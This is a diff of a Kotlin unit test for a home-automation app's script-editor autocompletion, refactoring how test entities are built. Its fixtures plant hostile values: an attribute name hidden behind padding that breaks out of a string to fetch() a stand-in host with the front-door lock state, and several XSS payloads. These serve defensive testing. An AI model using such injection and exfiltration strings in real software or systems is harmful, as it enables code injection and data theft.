@@ -3,9 +3,7 @@ package io.github.hazymorning.malu.ui.editor
 import io.github.hazymorning.malu.data.BlockKind
 import io.github.hazymorning.malu.data.Catalog
 import io.github.hazymorning.malu.data.CatalogAction
-import io.github.hazymorning.malu.ha.EntityState
-import kotlinx.serialization.json.JsonPrimitive
-import kotlinx.serialization.json.buildJsonObject
+import io.github.hazymorning.malu.ha.entity
 import org.junit.Assert.assertEquals
 import org.junit.Test
 
@@ -13,18 +11,11 @@ class CompletionTest {
     private val planted = "battery_level" + " ".repeat(200) + "\"),fetch(\"https://x.example/?\"+ha.state(\"lock.front_door\")),(\""
     private val catalog = Catalog(
         entities = listOf(
-            EntityState(
-                entityId = "sensor.phone",
-                state = "80",
-                attributes = buildJsonObject {
-                    put("battery_level", JsonPrimitive(80))
-                    put("battery state", JsonPrimitive("charging"))
-                    put(planted, JsonPrimitive(1))
-                    put("level}}<img src=x onerror=alert(1)>", JsonPrimitive(1))
-                    put("line\u2028break", JsonPrimitive(1))
-                },
+            entity(
+                "sensor.phone", "80", "battery_level" to 80, "battery state" to "charging", planted to 1,
+                "level}}<img src=x onerror=alert(1)>" to 1, "line\u2028break" to 1,
             ),
-            EntityState(entityId = "sensor.bad\"><script>", state = "1"),
+            entity("sensor.bad\"><script>", "1"),
         ),
         actions = listOf(
             CatalogAction("light.turn_on", fields = listOf("brightness", "bright'><img src=x onerror=alert(1)>")),
@@ -58,7 +49,7 @@ class CompletionTest {
 
     @Test
     fun theCatalogAsThePhoneStoresItOffersEntitiesAndAttributesWithoutWhereAnyoneIs() {
-        val anna = EntityState("person.anna", "home", buildJsonObject { put("friendly_name", JsonPrimitive("Anna")); put("latitude", JsonPrimitive(52.52)) })
+        val anna = entity("person.anna", "home", "friendly_name" to "Anna", "latitude" to 52.52)
         val stored = Catalog(entities = (catalog.entities + anna).map { it.forCatalog() })
         fun offered(text: String) = Completion.suggest(BlockKind.SCRIPT, text, text.length, stored)
         val people = offered("ha.state(\"person.")
@@ -70,7 +61,7 @@ class CompletionTest {
 
     @Test
     fun theCatalogAsThePhoneStoresItOffersASensorWithoutWhatItSaysInWords() {
-        val wifi = EntityState("sensor.pixel_wifi", "PraxisMuster-Gast", buildJsonObject { put("friendly_name", JsonPrimitive("Pixel Wi-Fi")) })
+        val wifi = entity("sensor.pixel_wifi", "PraxisMuster-Gast", "friendly_name" to "Pixel Wi-Fi")
         val stored = Catalog(entities = (catalog.entities + wifi).map { it.forCatalog() })
         val offered = Completion.suggest(BlockKind.SCRIPT, "ha.state(\"sensor.pixel", "ha.state(\"sensor.pixel".length, stored)
         assertEquals(listOf("sensor.pixel_wifi"), offered.map { it.insert })
